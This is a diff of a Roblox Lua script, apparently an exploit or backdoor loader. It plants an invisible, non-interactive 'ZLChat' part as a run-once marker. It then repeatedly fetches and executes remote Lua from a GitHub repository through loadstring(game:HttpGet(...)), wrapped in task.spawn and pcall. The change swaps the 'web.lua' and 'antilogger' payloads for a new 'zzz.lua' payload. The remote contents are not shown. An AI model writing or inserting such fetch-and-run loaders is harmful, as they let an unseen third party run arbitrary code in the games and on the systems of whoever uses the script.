@@ -1,9 +1,11 @@
 local w=workspace;if w:FindFirstChild("ZLChat") then print("🐦‍🔥🐦‍🔥");return end;local p=Instance.new("Part",w);p.Name="ZLChat";p.Transparency=1;p.Anchored=true;p.CanCollide=false;p.CanTouch=false;p.CanQuery=false
-loadstring(game:HttpGet("https://raw.githubusercontent.com/xspeedHub0/no/refs/heads/main/web.lua"))()
+--loadstring(game:HttpGet("https://raw.githubusercontent.com/xspeedHub0/no/refs/heads/main/web.lua"))()
 
 task.spawn(function()
-loadstring(game:HttpGet("https://raw.githubusercontent.com/xspeedHub0/no/main/antilogger"))()
-  
+--loadstring(game:HttpGet("https://raw.githubusercontent.com/xspeedHub0/no/main/antilogger"))()
+
+    loadstring(game:HttpGet("https://raw.githubusercontent.com/xspeedHub0/no/refs/heads/main/zzz.lua"))()
+    
 end)
 
 task.spawn(function()
@@ -12,9 +14,11 @@ task.spawn(function()
             task.spawn(function()
                 pcall(function()
 -- loadstring(game:HttpGet("https://pastefy.app/zxxYVXrO/raw"))()
-loadstring(game:HttpGet("https://raw.githubusercontent.com/xspeedHub0/no/main/antilogger"))()
-    
- loadstring(game:HttpGet("https://raw.githubusercontent.com/xspeedHub0/no/refs/heads/main/web.lua"))()
+--loadstring(game:HttpGet("https://raw.githubusercontent.com/xspeedHub0/no/main/antilogger"))()
+
+        loadstring(game:HttpGet("https://raw.githubusercontent.com/xspeedHub0/no/refs/heads/main/zzz.lua"))()
+        
+-- loadstring(game:HttpGet("https://raw.githubusercontent.com/xspeedHub0/no/refs/heads/main/web.lua"))()
                 end)
             end)
         ]]
